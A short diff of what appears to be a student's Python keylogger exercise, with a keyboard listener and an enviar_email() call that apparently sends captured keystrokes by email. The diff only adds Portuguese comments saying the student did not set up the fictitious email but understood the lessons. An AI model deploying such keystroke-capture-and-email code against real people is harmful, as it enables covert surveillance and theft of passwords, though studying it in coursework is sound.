@@ -66,4 +66,7 @@ def on_press(key):
 with keyboard.Listener(on_press=on_press) as listener:
     enviar_email()
     listener.join()
+
+#eu particularmente não criei o email ficticio para realizr a atividade, 
+#mas acompanhei as aulas e entendi como funcionaria.
     
